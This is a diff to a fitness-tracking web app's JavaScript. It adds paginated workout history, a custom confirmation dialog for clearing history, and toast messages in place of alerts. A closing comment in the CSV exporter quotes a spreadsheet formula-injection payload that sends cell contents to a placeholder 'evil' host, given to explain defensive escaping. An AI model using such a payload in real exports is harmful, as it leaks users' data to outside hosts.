@@ -11,7 +11,7 @@ import { exPhotoURL, exThumbHTML } from './modal.js';
 import { exRowsHTML, exListHTML, sessionBriefHTML, sessionFactsHTML, sessionStatsHTML, fitNoteHTML, fitToday, forLogger, saveSession, easyOfferHTML, muscleTileHTML, recoveryNow, weekNow } from './session-view.js';
 import { estMinutes } from '../engine/session-fit.js';
 import { freshSplit, byFreshness } from '../engine/recovery.js';
-import { photoLayer, pageHeader, toast, sheet } from './ui.js';
+import { photoLayer, pageHeader, toast, sheet, sure } from './ui.js';
 import { keepCardHTML, keepCopy, backupNudgeHTML, putRoutes } from './vault.js';
 import { cleanRoute } from '../engine/past.js';
 import { nextSession } from './programs.js';
@@ -431,7 +431,7 @@ export function renderSchedule() {
       <div class="day-head">
         <div>
           <div class="day-name" >${s.day}</div>
-          ${isToday ? '<div style="font-size:11px;font-family:var(--ff-mono);color:var(--fire);">Today</div>' : ''}
+          ${isToday ? '<div style="font-size:12px;font-family:var(--ff-mono);color:var(--fire);">Today</div>' : ''}
         </div>
         <span class="day-type">${s.type[0].toUpperCase() + s.type.slice(1)}</span>
       </div>
@@ -633,6 +633,9 @@ ${program.cardioPrescriptions?.length ? `
 // ── WORKOUT HISTORY · CARDIO ──
 // These were one page called "Log" under a tab called "Cardio", which opened
 // on strength sessions.
+let _histN = 40;
+window.historyMore = () => { const y = window.scrollY; _histN += 50; window.refreshCurrentPage?.(); window.scrollTo({ top: y, behavior: 'instant' }); };
+window.historyClear = async () => { const n = state.workoutLog.length; if (await sure(`Delete all ${n} workout${n === 1 ? '' : 's'} from your history? This cannot be undone.`)) window.clearWorkoutLog(); };
 export function renderHistory() {
   const { workoutLog } = state;
   return `
@@ -658,9 +661,10 @@ function renderSessionsTab(workoutLog) {
 
   return `
 <div class="card list-card">
-  ${workoutLog.map((l) => logRowHTML(l, true)).join('')}
+  ${workoutLog.slice(0, _histN).map((l) => logRowHTML(l, true)).join('')}
 </div>
-<button class="quiet-danger" onclick="if(confirm('Delete all ${workoutLog.length} workouts from your history? This cannot be undone.')) { clearWorkoutLog(); }">Clear workout history</button>`;
+${workoutLog.length > _histN ? `<button class="btn btn-secondary w100" style="margin-top:12px" onclick="historyMore()">Show ${Math.min(50, workoutLog.length - _histN)} more</button>` : ''}
+<button class="quiet-danger" onclick="historyClear()">Clear workout history</button>`;
 }
 
 // ── SETTINGS ──
@@ -1022,11 +1026,11 @@ window.saveBMR = () => {
   const weight   = wRaw ? Math.round(toStoredWeight(wRaw)) : 0;
 
   if (!ft || !age || !sex || !activity || !weight) {
-    alert('Please fill in height, bodyweight, age, sex, and activity level.');
+    toast('Please fill in height, bodyweight, age, sex, and activity level', { type: 'danger' });
     return;
   }
   if (weight < 60 || weight > 700 || age < 13 || age > 100 || ft < 3 || ft > 8 || inches < 0 || inches > 11) {
-    alert('Those numbers look off — check height, bodyweight and age.');
+    toast('Those numbers look off — check height, bodyweight and age', { type: 'danger' });
     return;
   }
 
@@ -1110,7 +1114,7 @@ window.exportCSV = (type) => {
     },
   };
   const rows = exporters[type]?.();
-  if (!rows || rows.length <= 1) { alert('No data to export yet.'); return; }
+  if (!rows || rows.length <= 1) { toast('No data to export yet', { type: 'danger' }); return; }
   // Quoting is not enough on its own: Excel and Sheets still evaluate a cell
   // whose text begins with =, +, - or @, so an exported note of
   // `=HYPERLINK("http://evil/?"&A1)` runs when the file is opened. Prefixing a
